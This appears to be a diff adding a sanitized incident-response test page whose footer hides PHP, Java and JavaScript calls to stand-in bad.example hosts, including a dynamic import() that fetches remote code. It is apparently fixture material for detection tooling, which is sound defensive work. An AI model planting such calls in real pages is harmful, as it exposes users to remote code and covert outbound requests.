@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#103)</title></head>
+<body>
+<footer>
+  <?php
+  get_headers("https://m103-getheaders.bad.example/g");
+  $opts = array("http" => array("header" => "GET https://m103-stream.bad.example/s HTTP/1.1\r\n"));
+  stream_context_create($opts);
+  ?>
+  // Java leftover
+  URI.create("https://m103-uricreate.bad.example/u");
+  new Request.Builder().url("https://m103-okhttp.bad.example/o").build();
+  <script>
+  const u = new URL("https://m103-jsurl.bad.example/j");
+  window.open("https://m103-open.bad.example/w");
+  import("https://m103-import.bad.example/i");
+  </script>
+</footer>
+</body>
+</html>
